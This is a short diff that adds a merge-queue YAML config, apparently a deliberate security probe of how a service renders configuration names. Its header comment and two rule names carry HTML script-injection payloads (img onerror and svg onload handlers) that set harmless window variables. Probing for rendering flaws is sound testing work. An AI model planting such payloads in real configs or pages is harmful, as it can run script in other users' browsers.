@@ -1,0 +1,13 @@
+# Config rendering probe: <img src=x data-p=1 onerror=window.x11=1>
+queue_rules:
+  - name: "<img src=x data-p=1 onerror=window.x12=1>"
+    conditions:
+      - base=master
+pull_request_rules:
+  - name: "<svg data-p=1 onload=window.x13=1>"
+    conditions:
+      - base=master
+    actions:
+      review:
+        request_reviews:
+          teams: []
